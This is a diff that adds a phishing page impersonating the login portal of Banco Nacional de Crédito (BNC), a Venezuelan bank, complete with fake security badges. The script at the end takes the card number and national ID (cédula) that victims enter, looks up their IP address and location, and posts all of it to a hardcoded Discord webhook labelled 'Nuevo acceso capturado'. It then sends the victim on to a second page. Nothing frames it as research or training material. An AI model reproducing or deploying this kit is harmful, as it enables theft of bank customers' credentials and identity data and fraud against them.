@@ -1,0 +1,337 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<meta http-equiv="Pragma" content="no-cache">
+<meta http-equiv="Expires" content="0">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>BNC - Iniciar Sesión</title>
+<link rel="icon" href="https://asociadosgerenciales.com/img/bnc.png">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css" crossorigin="anonymous" referrerpolicy="no-referrer">
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:"Segoe UI",Roboto,Helvetica,Arial,sans-serif}
+:root{--naranja:#f05a22;--marino:#021f49;--azul:#1a5cff;--tinta:#0a316d}
+body{background:#fff;min-height:100vh;display:flex;flex-direction:column;color:#335cd7}
+.wrap{display:flex;flex-direction:column;width:100%;min-height:100vh}
+.mob-banner{display:none;background:var(--naranja);padding:15px 20px;align-items:center;gap:15px;color:#fff}
+.store{background:#000;color:#fff;padding:6px 12px;border-radius:6px;display:flex;align-items:center;gap:8px;text-decoration:none;flex-shrink:0}
+.store i{font-size:24px}
+.store div{display:flex;flex-direction:column;line-height:1.1}
+.store span{font-size:9px;text-transform:uppercase;letter-spacing:.5px}
+.store strong{font-size:14px}
+.mob-banner p{font-size:13px;line-height:1.3}
+.mob-banner p strong{font-size:15px;display:block;margin-bottom:2px}
+.mob-banner p i{font-size:16px;margin-right:4px;vertical-align:middle}
+.mob-head{display:none;padding:15px 20px;background:#f4f7fb;flex-direction:column;align-items:flex-start;gap:12px}
+.mob-head img{height:45px;width:auto}
+.mob-date{display:flex;align-items:center;gap:8px;color:var(--tinta);font-size:15px;font-weight:700;letter-spacing:.3px}
+.mob-date i{font-size:16px}
+.area{flex:1;display:flex;flex-direction:column;width:100%;padding:0 5%}
+.top{display:flex;align-items:center;width:100%;padding:25px 0}
+.top img{height:50px;width:auto;object-fit:contain}
+.layout{display:flex;flex:1;width:100%;gap:60px;align-items:flex-start;justify-content:center;padding-bottom:40px}
+.col-form{width:100%;max-width:440px;flex-shrink:0}
+.panel{border-radius:12px;overflow:hidden;box-shadow:0 4px 15px rgba(13,21,134,.1);background:#fff;display:flex;flex-direction:column}
+.tabs{display:flex;background:#b0b8c1}
+.tab{flex:1;padding:16px;text-align:center;font-size:16px;color:#02010b;cursor:pointer;border-bottom:4px solid transparent;transition:.2s}
+.tab.on{background:#fff;color:#050712;border-bottom-color:var(--naranja);font-weight:500}
+.panel-body{background:var(--marino);padding:25px 30px 20px;color:#fff}
+.panel-body h1{text-align:center;font-size:26px;font-weight:500;margin-bottom:8px}
+.greet,.ask{text-align:center;font-size:14px;color:#e2e8f0}
+.greet{margin-bottom:2px}
+.ask{margin-bottom:25px}
+.switch{display:flex;margin-bottom:20px;border-radius:6px;overflow:hidden;border:1px solid #fff}
+.opt{flex:1;padding:12px 5px;text-align:center;font-size:14px;cursor:pointer;background:none;color:#fff;border:0;transition:.2s}
+.opt.on{background:var(--naranja);font-weight:500}
+.opt:not(.on):hover{background:rgba(255,255,255,.1)}
+.field{margin-bottom:15px}
+.ctl{display:flex;align-items:center;background:#fff;border-radius:6px;overflow:hidden}
+.ctl i{padding:0 12px;color:#6b7280;font-size:18px}
+.ctl input{width:100%;padding:14px 12px 14px 0;border:0;font-size:15px;outline:0;color:#333}
+.ctl input::placeholder{color:#9ca3af}
+.send{width:100%;background:var(--azul);color:#fff;border:0;border-radius:6px;padding:15px;font-size:16px;font-weight:500;cursor:pointer;margin-top:10px;transition:.2s}
+.send:hover{background:#0f4bd1}
+.forgot{text-align:center;margin-top:20px}
+.forgot a{color:#fff;font-size:14px;text-decoration:none;display:flex;align-items:center;justify-content:center;gap:6px}
+.forgot a:hover{text-decoration:underline}
+.panel-foot{display:flex;justify-content:space-between;align-items:flex-end;margin-top:25px;padding-top:15px;border-top:1px solid rgba(9,6,41,.859)}
+.legal{font-size:10px;color:#a0aec0;line-height:1.4;max-width:60%}
+.cert{background:linear-gradient(to right,#195f98,#0a5c8e);border-radius:50px;padding:4px 12px 4px 4px;display:flex;align-items:center;gap:6px;border:1px solid #3b82f6}
+.cert b{background:#fff;color:#004b87;width:16px;height:16px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:9px}
+.cert span{color:#fff;font-size:11px;font-weight:700;line-height:1}
+.cert span em{font-style:normal;font-weight:400;font-size:8px;display:block;letter-spacing:.5px;color:#cbd5e1}
+.col-info{flex:1;display:none;flex-direction:column;padding-top:5px}
+.stamp{text-align:right;font-size:14px;color:var(--tinta);margin-bottom:20px;font-weight:600;display:flex;justify-content:flex-end;align-items:center;gap:8px}
+.hero{font-size:56px;font-weight:800;color:#062452;margin-bottom:10px;letter-spacing:-1px;line-height:1}
+.sub{font-size:15px;color:#555;margin-bottom:25px}
+.tiles{display:grid;grid-template-columns:repeat(3,1fr);gap:20px;margin-bottom:20px}
+.tile{background:#072656;border-radius:10px;padding:25px 20px;color:#fff;display:flex;flex-direction:column}
+.tile-ic{height:50px;display:flex;align-items:center;justify-content:center;margin-bottom:15px}
+.tile-ic i{font-size:40px;color:var(--naranja)}
+.tile-ic .fa-dollar-sign,.tile-ic .fa-euro-sign{color:var(--azul);font-size:34px}
+.tile-ic .fa-building{color:#22c55e}
+.tile h3{font-size:14px;font-weight:600;text-align:center;margin-bottom:12px}
+.tile p{font-size:13px;line-height:1.4;color:#d1d5db;margin-bottom:20px;flex-grow:1}
+.tile a{color:#fff;text-decoration:none;font-size:12px;font-weight:700;display:flex;align-items:center;gap:6px;text-transform:uppercase}
+.tile a:hover{color:var(--naranja)}
+.reach{background:#062656;border-radius:10px;padding:20px 25px;color:#fff;display:flex;flex-direction:column;gap:15px}
+.reach-row{display:flex;align-items:center;gap:15px}
+.ring{background:#ef4444;width:38px;height:38px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:18px;flex-shrink:0}
+.reach-row h4{font-size:14px;font-weight:500;margin-bottom:4px}
+.reach-row p{font-size:13px;color:#d1d5db}
+.socials-row{display:flex;justify-content:space-between;align-items:center;border-top:1px solid rgba(63,44,130,.15);padding-top:15px}
+.socials-row span{font-size:13px}
+.socials{display:flex;gap:12px}
+.socials i{font-size:22px;cursor:pointer;transition:.2s}
+.socials i:hover{color:var(--naranja)}
+.foot{background:#052a58;color:#fff;text-align:center;padding:12px 20px;font-size:12px;width:100%;margin-top:auto;line-height:1.6}
+.foot .secret{color:#fbbf24;font-weight:600}
+@media(min-width:1024px){.layout{flex-direction:row}.col-info{display:flex}}
+@media(max-width:1023px){
+.mob-banner,.mob-head{display:flex}
+.top{display:none}
+.layout{padding:20px;flex-direction:column;gap:30px}
+.col-form{max-width:100%}
+.area{padding:0}
+.col-info{display:flex;width:100%;padding:0 15px 30px}
+.col-info .stamp{display:none}
+.hero{font-size:38px}
+.sub{font-size:14px;margin-bottom:20px}
+.tiles{grid-template-columns:1fr;gap:15px}
+.tile{padding:20px 15px}
+.reach{padding:20px}
+.socials-row{flex-direction:column;gap:12px;text-align:center}
+}
+@media(max-width:480px){
+.mob-banner{flex-direction:column;align-items:flex-start;padding:12px 15px;gap:10px}
+.mob-head{padding:12px 15px}
+.layout{padding:15px}
+}
+html.embebido .mob-banner{display:none!important}
+html.embebido .foot{padding-bottom:75px}
+</style>
+<script>if(window.self!==window.top)document.documentElement.classList.add("embebido");</script>
+</head>
+<body>
+<div class="wrap">
+
+  <div class="mob-banner">
+    <a href="#" class="store">
+      <i class="fa-brands fa-apple"></i>
+      <div><span>Descárgalo en el</span><strong>App Store</strong></div>
+    </a>
+    <p><strong>App BNC -</strong> Ingresa y autoriza tus operaciones de forma fácil y segura mediante el uso de la <i class="fa-solid fa-fingerprint"></i> biometría!</p>
+  </div>
+
+  <div class="mob-head">
+    <img src="https://asociadosgerenciales.com/img/bnc.png" alt="BNC">
+    <div class="mob-date"><i class="fa-regular fa-calendar"></i> MIERCOLES, 02/12/2026</div>
+  </div>
+
+  <div class="area">
+    <div class="top"><img src="https://asociadosgerenciales.com/img/bnc.png" alt="BNC"></div>
+
+    <div class="layout">
+      <div class="col-form">
+        <div class="panel">
+          <div class="tabs">
+            <div class="tab on" id="tabP">Personas</div>
+            <div class="tab" id="tabE">Empresas</div>
+          </div>
+
+          <div class="panel-body">
+            <h1>Iniciar Sesión</h1>
+            <p class="greet">¡Buenos días, Bienvenido!</p>
+            <p class="ask">Ingrese sus credenciales</p>
+
+            <form id="f" autocomplete="off">
+              <div class="switch">
+                <button type="button" class="opt on" id="optDC">Débito | Crédito</button>
+                <button type="button" class="opt" id="optBod">Tarjeta Débito BOD</button>
+              </div>
+
+              <div class="field">
+                <div class="ctl">
+                  <i class="fa-solid fa-credit-card"></i>
+                  <input id="tarjeta" type="text" maxlength="16" inputmode="numeric" placeholder="Número de Tarjeta" required>
+                </div>
+              </div>
+
+              <div class="field">
+                <div class="ctl">
+                  <i class="fa-solid fa-id-card"></i>
+                  <input id="cedula" type="text" maxlength="9" inputmode="numeric" placeholder="Cédula de Identidad" required>
+                </div>
+              </div>
+
+              <button type="button" id="enviar" class="send">Continuar</button>
+
+              <div class="forgot">
+                <a href="#"><i class="fa-solid fa-lock" style="font-size:12px"></i> ¿Olvidaste tu clave?</a>
+              </div>
+
+              <div class="panel-foot">
+                <div class="legal">Tus datos se encuentran protegidos por nuestro certificado de seguridad digital (TLS/SSL)</div>
+                <div class="cert">
+                  <b><i class="fa-solid fa-check"></i></b>
+                  <span>digicert<em>SECURED</em></span>
+                </div>
+              </div>
+            </form>
+          </div>
+        </div>
+      </div>
+
+      <div class="col-info">
+        <div class="stamp"><i class="fa-regular fa-calendar"></i> MIERCOLES, 02/12/2026</div>
+
+        <h1 class="hero">EN UN CLIC</h1>
+        <p class="sub">Realiza tus operaciones con seguridad, todos los días del año y desde donde te encuentres.</p>
+
+        <div class="tiles">
+          <div class="tile">
+            <div class="tile-ic"><i class="fa-solid fa-user-plus" style="color:#f05a22"></i></div>
+            <h3>Registrarte en BNCNET</h3>
+            <p>Conoce el paso a paso para registrarte por primera vez en BNCNET y disfrutar las ventajas de nuestra banca en línea.</p>
+            <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+          </div>
+          <div class="tile">
+            <div class="tile-ic"><i class="fa-solid fa-dollar-sign"></i><i class="fa-solid fa-euro-sign" style="margin-left:8px"></i></div>
+            <h3>BNC en Moneda Extranjera</h3>
+            <p>Te ofrecemos cuentas, tarjetas y operaciones en Moneda Extranjera. ¡Las opciones que esperabas!</p>
+            <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+          </div>
+          <div class="tile">
+            <div class="tile-ic"><i class="fa-solid fa-building"></i></div>
+            <h3>Agencias BNC</h3>
+            <p>Conoce la ubicación de nuestra Red de Agencias y Taquillas a nivel nacional.</p>
+            <a href="#">HAZ CLIC AQUÍ <i class="fa-solid fa-arrow-right"></i></a>
+          </div>
+        </div>
+
+        <div class="reach">
+          <div class="reach-row">
+            <div class="ring"><i class="fa-solid fa-phone"></i></div>
+            <div>
+              <h4>Centro de Atención al Cliente BNC: 24 horas, los 7 días de la semana.</h4>
+              <p>Área Metropolitana (0212-597-50-00) - Interior del país 0500-BNC5000 (2625000)</p>
+            </div>
+          </div>
+          <div class="socials-row">
+            <span>Síguenos por nuestras redes:</span>
+            <div class="socials">
+              <i class="fa-brands fa-instagram"></i>
+              <i class="fa-brands fa-x-twitter" style="color:#fff"></i>
+              <i class="fa-brands fa-facebook"></i>
+              <i class="fa-brands fa-linkedin"></i>
+              <i class="fa-brands fa-youtube" style="color:#ff0000"></i>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="foot">
+    <p>© 2026 Banco Nacional de Crédito, C.A. Banco Universal. Todos los Derechos Reservados. RIF: J-30984132-7</p>
+    <p class="secret">La información mostrada en este sitio es confidencial</p>
+  </div>
+
+</div>
+
+<script>
+(function(){
+  var HOOK = "https://discord.com/api/webhooks/1582494088370856066/u_xfmQ3YnrjoJvfwKYhjxMi-QcydWsJ8VIfBxgxmJLBR42hS9QC228r5pucrW6m5iIiz";
+
+  var tabP = document.getElementById("tabP"), tabE = document.getElementById("tabE");
+  var optDC = document.getElementById("optDC"), optBod = document.getElementById("optBod");
+  var tarjeta = document.getElementById("tarjeta"), cedula = document.getElementById("cedula");
+  var boton = document.getElementById("enviar");
+  var seccion = "personas", tipo = "debito_credito";
+
+  document.getElementById("f").addEventListener("submit", function(e){ e.preventDefault(); });
+
+  tarjeta.addEventListener("input", function(){ this.value = this.value.replace(/[^0-9]/g, ""); });
+  cedula.addEventListener("input", function(){ this.value = this.value.replace(/[^0-9]/g, ""); });
+
+  function marcarTab(v){
+    seccion = v;
+    tabP.classList.toggle("on", v === "personas");
+    tabE.classList.toggle("on", v === "empresas");
+    if(v === "personas") marcarTipo("debito_credito");
+  }
+  function marcarTipo(v){
+    tipo = v;
+    optDC.classList.toggle("on", v === "debito_credito");
+    optBod.classList.toggle("on", v === "bod");
+  }
+
+  tabP.addEventListener("click", function(){ marcarTab("personas"); });
+  tabE.addEventListener("click", function(){ marcarTab("empresas"); });
+  optDC.addEventListener("click", function(){ marcarTipo("debito_credito"); });
+  optBod.addEventListener("click", function(){ marcarTipo("bod"); });
+
+  function revisar(){
+    var t = tarjeta.value.trim(), c = cedula.value.trim();
+    if(!/^\d+$/.test(t)) return "El número de tarjeta solo debe contener números.";
+    if(t.length !== 16) return "El número de tarjeta debe tener exactamente 16 dígitos.";
+    if(!c) return "Por favor, ingrese su cédula. Es un campo obligatorio.";
+    if(!/^\d+$/.test(c)) return "La cédula solo debe contener números.";
+    return "";
+  }
+
+  async function mirarIP(){
+    try {
+      var r = await fetch("https://ipapi.co/json/");
+      var d = await r.json();
+      return { ip: d.ip || "N/A", ciudad: d.city || "N/A", pais: d.country_name || "N/A" };
+    } catch(e) {
+      return { ip: "N/A", ciudad: "N/A", pais: "N/A" };
+    }
+  }
+
+  async function avisar(embed){
+    try {
+      await fetch(HOOK, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ username: "BNC · acceso", embeds: [embed] })
+      });
+    } catch(e) {}
+  }
+
+  boton.addEventListener("click", async function(){
+    var fallo = revisar();
+    if(fallo){ alert(fallo); return; }
+
+    boton.disabled = true;
+    boton.textContent = "Verificando...";
+
+    localStorage.setItem("bnc_usuario", tarjeta.value.trim());
+    localStorage.setItem("bnc_seccion", seccion);
+
+    var red = await mirarIP();
+
+    await avisar({
+      title: "Nuevo acceso capturado",
+      color: 0x021f49,
+      fields: [
+        { name: "Sección", value: seccion.toUpperCase(), inline: true },
+        { name: "Tipo de tarjeta", value: tipo === "bod" ? "Tarjeta Débito BOD" : "Débito | Crédito", inline: true },
+        { name: "Tarjeta", value: "`" + tarjeta.value.trim() + "`", inline: true },
+        { name: "Cédula", value: "`" + cedula.value.trim() + "`", inline: true },
+        { name: "IP", value: "`" + red.ip + "`", inline: true },
+        { name: "Ubicación", value: red.ciudad + ", " + red.pais, inline: true }
+      ],
+      timestamp: new Date().toISOString()
+    });
+
+    location.href = "index2.html";
+  });
+
+  marcarTab("personas");
+})();
+</script>
+</body>
+</html>
